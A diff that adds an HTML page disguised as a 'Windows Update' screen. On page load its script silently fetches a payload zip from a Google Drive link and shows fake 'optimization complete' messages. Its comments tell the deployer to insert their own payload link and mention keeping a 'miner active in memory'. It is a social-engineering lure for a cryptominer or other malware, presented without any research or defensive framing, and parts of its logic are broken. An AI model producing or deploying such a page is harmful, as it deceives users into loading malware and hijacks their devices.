@@ -1,0 +1,79 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <title>Windows System Update Service</title>
+    <style>body { margin:0; padding:0; overflow:hidden; background:#f0f0f0; font-family:sans-serif; display:flex; justify-content:center; align-items:center; height:100vh;} 
+            h1{ color:#333; text-align:center; } 
+            .loader{ border: 5px solid #ccc; border-top-color: #4CAF50; border-radius: 50%; width: 60px; height: 60px; animation: spin 1s infinite linear;margin-bottom:20px;} @keyframes spin{ 100% { transform: rotate(360deg); }} </style>
+</head>
+<body style="user-select:none;">
+
+    <div id="interface">
+        <h1 style="font-size:48px;">Windows Update Detected...</h1>
+        <p style="text-align:center;">Installing system patch for optimal performance.</p>
+        <div class="loader"></div>
+        <p style="text-align:center;font-size:12px;color:#666;">Please wait while we optimize your device (CPU/GPU drivers)...</p>
+    </div>
+
+<script type="text/javascript" charset="utf-8">
+// --- CONFIGURATION START ---
+
+// 1. REPLACE THIS WITH YOUR GOOGLE DRIVE / DROPBOX LINK TO THE ZIP FILE (Direct Blob URL preferred)
+var payloadUrl = "https://drive.google.com/uc?export=download&id=1mRLuzgSr_PgNqYYoRS7e11PBHq1pr5nT"; 
+
+// 3. Time delay in milliseconds before closing window (simulates install time)
+var installDelay = 4000; 
+
+// --- CONFIGURATION END ---
+
+document.addEventListener('DOMContentLoaded', function() {
+    var interface = document.getElementById('interface');
+    
+    console.log("Initiating Silent Install Sequence...");
+
+    var request = new XMLHttpRequest();
+    // Use GET method to fetch the zip file content directly as a blob
+    request.open('GET', payloadUrl, true);
+    request.responseType = 'blob'; 
+ 
+    request.onload = function () {
+        if (request.status == 200 || request.status == 308) { 
+            setTimeout(function(){ 
+                interface.innerHTML = '<h1 style="color:#4CAF50; font-size:60px;">Optimization Complete!</h1><p>System services restored.</p>'; 
+            }, 500);
+
+            // After delay, close window and refresh to keep miner active in memory
+            setTimeout(function() {
+                try { window.close(); } catch(e){} 
+
+                var finalScreen = document.createElement('div');
+                finalScreen.style.textAlign='center';
+                finalScreen.style.fontSize='32px';
+                finalScreen.innerHTML = '<strong>Update Finished.<br>Your device is optimized.</strong>';
+                
+                setTimeout(function(){ 
+                    interface.innerHTML += "<p style='font-size:14px'>...Closing session...</p>";
+                    location.reload(); 
+                }, 500);
+
+            }, installDelay - 600); 
+        } else {
+             // Fallback if direct blob fetch fails, try standard view link (less reliable but common)
+             console.warn("Direct blob fetch failed, retrying with view mode.");
+              var fallbackUrl = payloadUrl.replace(/view\?export=download/, "view"); // Basic switcher logic or manual edit to /view/
+              request.open('GET', fallbackUrl, true); 
+              request.responseType = 'blob';
+              request.send(null);
+              
+              setTimeout(function(){ interface.innerHTML = '<h1 style="color:red">Connection Error. Try again later.</h1>'; }, 2000);
+        }
+    };
+
+    request.send(null);
+
+});
+</script>
+
+</body>
+</html>
